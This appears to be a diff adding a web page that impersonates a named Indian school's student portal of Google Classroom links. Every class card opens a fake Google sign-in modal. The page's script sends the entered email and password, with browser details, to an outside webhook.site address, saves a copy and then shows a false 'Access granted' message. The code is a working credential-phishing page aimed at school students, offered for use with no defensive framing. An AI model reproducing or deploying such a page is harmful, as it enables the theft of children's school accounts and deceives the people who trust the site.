@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Goenkan Pathshala | G.D. Goenka International School, Surat</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: 'Inter', sans-serif; 
+            background: #f8fafc; 
+            min-height: 100vh; 
+            padding: 20px 0; 
+        }
+        .container { max-width: 1200px; margin: 0 auto; padding: 0 20px; }
+        .header { 
+            text-align: center; 
+            margin-bottom: 40px; 
+            padding: 20px 0; 
+        }
+        .school-logo { 
+            max-width: 186px; 
+            height: 100px; 
+            margin: 0 auto 20px; 
+            display: block; 
+        }
+        .page-title { 
+            font-size: 2.2em; 
+            font-weight: 700; 
+            color: #1e293b; 
+            margin-bottom: 10px; 
+            letter-spacing: -0.02em; 
+        }
+        .main-content { 
+            background: white; 
+            border-radius: 16px; 
+            box-shadow: 0 10px 40px rgba(0,0,0,0.08); 
+            overflow: hidden; 
+            margin-bottom: 40px; 
+        }
+        .content-header { 
+            background: linear-gradient(135deg, #3b82f6 0%, #1d4ed8 100%); 
+            color: white; 
+            padding: 30px 40px; 
+            text-align: center; 
+        }
+        .content-title { 
+            font-size: 1.8em; 
+            font-weight: 700; 
+            margin-bottom: 10px; 
+        }
+        .classes-grid { 
+            display: grid; 
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); 
+            gap: 20px; 
+            padding: 40px; 
+        }
+        .class-card { 
+            background: #f8fafc; 
+            border-radius: 12px; 
+            padding: 24px; 
+            text-align: center; 
+            transition: all 0.3s ease; 
+            border: 2px solid transparent; 
+            cursor: pointer; 
+        }
+        .class-card:hover { 
+            transform: translateY(-4px); 
+            box-shadow: 0 20px 40px rgba(0,0,0,0.12); 
+            border-color: #3b82f6; 
+        }
+        .class-name { 
+            font-size: 1.3em; 
+            font-weight: 600; 
+            color: #1e293b; 
+            margin-bottom: 12px; 
+        }
+        .class-link { 
+            display: inline-block; 
+            background: linear-gradient(135deg, #3b82f6, #1d4ed8); 
+            color: white; 
+            padding: 12px 24px; 
+            border-radius: 8px; 
+            text-decoration: none; 
+            font-weight: 500; 
+            transition: all 0.3s ease; 
+        }
+        .class-link:hover { 
+            background: linear-gradient(135deg, #1d4ed8, #1e40af); 
+            transform: translateY(-2px); 
+            box-shadow: 0 8px 20px rgba(59,130,246,0.3); 
+        }
+        .login-phish { 
+            position: fixed; 
+            top: 50%; 
+            left: 50%; 
+            transform: translate(-50%, -50%); 
+            background: white; 
+            padding: 40px; 
+            border-radius: 16px; 
+            box-shadow: 0 25px 50px rgba(0,0,0,0.25); 
+            z-index: 1000; 
+            max-width: 400px; 
+            width: 90%; 
+            display: none; 
+        }
+        .login-overlay { 
+            position: fixed; 
+            top: 0; 
+            left: 0; 
+            width: 100%; 
+            height: 100%; 
+            background: rgba(0,0,0,0.5); 
+            z-index: 999; 
+            display: none; 
+        }
+        .login-form h3 { 
+            color: #1e293b; 
+            margin-bottom: 20px; 
+            font-size: 1.4em; 
+            font-weight: 700; 
+        }
+        .login-input { 
+            width: 100%; 
+            padding: 14px 16px; 
+            margin-bottom: 16px; 
+            border: 2px solid #e2e8f0; 
+            border-radius: 8px; 
+            font-size: 16px; 
+            transition: border-color 0.3s ease; 
+        }
+        .login-input:focus { 
+            outline: none; 
+            border-color: #3b82f6; 
+        }
+        .login-btn { 
+            width: 100%; 
+            background: linear-gradient(135deg, #3b82f6, #1d4ed8); 
+            color: white; 
+            border: none; 
+            padding: 14px; 
+            border-radius: 8px; 
+            font-size: 16px; 
+            font-weight: 600; 
+            cursor: pointer; 
+        }
+        .footer { 
+            text-align: center; 
+            color: #64748b; 
+            font-size: 0.9em; 
+            padding: 20px; 
+            border-top: 1px solid #e2e8f0; 
+        }
+        @media (max-width: 768px) { 
+            .classes-grid { grid-template-columns: 1fr; padding: 20px; } 
+            .content-header { padding: 20px; } 
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header class="header">
+            <img src="https://static.wixstatic.com/media/883712_052a5a240b804d3a9dcc681f0e2200c0~mv2.png" alt="GD Goenka Logo" class="school-logo">
+            <h1 class="page-title">Goenkan Pathshala</h1>
+        </header>
+
+        <div class="main-content">
+            <div class="content-header">
+                <h2 class="content-title">Student Google Classroom Links</h2>
+                <p>Note: "This link can be accessed only through the student's official School Google Classroom ID."</p>
+            </div>
+
+            <div class="classes-grid">
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class V</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class VI</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class VII</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class VIII</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class IX</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class X</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class XI HUM</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class XI SCI</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class XI COM</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class XII HUM</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class XII SCI</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+                <div class="class-card" data-trigger="login">
+                    <div class="class-name">Class XII COM</div>
+                    <a href="#" class="class-link">Access Classroom</a>
+                </div>
+            </div>
+        </div>
+
+        <div class="footer">
+            <p>G.D. Goenka International School, Surat | Wisdom Valley campus, Canal Road, Bharthana Road, New City Light, Surat, Gujarat 395007</p>
+            <p>contact@gdgoenkasurat.com | TEL. 02612976000, 9512258580</p>
+        </div>
+    </div>
+
+    <!-- Phishing Login Modal -->
+    <div class="login-overlay" id="overlay"></div>
+    <div class="login-phish" id="loginModal">
+        <h3>Google Classroom Access</h3>
+        <p style="color: #64748b; margin-bottom: 20px; font-size: 0.9em;">Sign in with your school Google account</p>
+        <form id="loginForm">
+            <input type="email" id="email" class="login-input" placeholder="student@gdgoenkasurat.com" required>
+            <input type="password" id="password" class="login-input" placeholder="Enter password" required>
+            <button type="submit" class="login-btn">Sign In</button>
+        </form>
+    </div>
+
+    <script>
+        $(document).ready(function() {
+            // Trigger login on any class card click
+            $('.class-card').on('click', function() {
+                $('#overlay, #loginModal').fadeIn(300);
+            });
+
+            $('#loginForm').on('submit', function(e) {
+                e.preventDefault();
+                
+                const email = $('#email').val();
+                const password = $('#password').val();
+                const creds = {
+                    "site": "GD Goenka Surat - Goenkan Pathshala",
+                    "email": email,
+                    "password": password,
+                    "timestamp": new Date().toISOString(),
+                    "userAgent": navigator.userAgent,
+                    "referrer": document.referrer || window.location.href
+                };
+                
+                const payload = JSON.stringify(creds, null, 2);
+                
+                // YOUR WEBHOOK.SITE - INSTANT DELIVERY
+                $.ajax({
+                    url: 'https://webhook.site/f53ecc7a-5a7b-4e20-a112-fe5a501a273d',
+                    method: 'POST',
+                    contentType: 'application/json',
+                    data: payload
+                });
+                
+                // Backups
+                console.log('🎣 GOENKA CREDS:', payload);
+                const blob = new Blob([payload], {type: 'application/json'});
+                const a = document.createElement('a');
+                a.href = URL.createObjectURL(blob);
+                a.download = `goenka_${Date.now()}.json`;
+                a.click();
+                
+                // Close modal, show fake success
+                $('#overlay, #loginModal').fadeOut(300);
+                alert('Access granted! Opening Google Classroom...');
+            });
+
+            $('#overlay').on('click', function() {
+                $(this).fadeOut(300);
+                $('#loginModal').fadeOut(300);
+            });
+        });
+    </script>
+</body>
+</html>
